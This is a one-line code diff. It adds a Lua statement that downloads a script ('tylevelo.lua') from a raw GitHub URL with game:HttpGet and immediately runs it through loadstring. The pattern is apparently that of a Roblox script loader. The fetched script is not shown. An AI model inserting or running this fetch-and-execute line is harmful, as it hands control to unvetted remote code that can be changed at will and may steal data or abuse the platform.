@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://raw.githubusercontent.com/nikituir-droid/tylevo/refs/heads/main/tylevelo.lua"))()
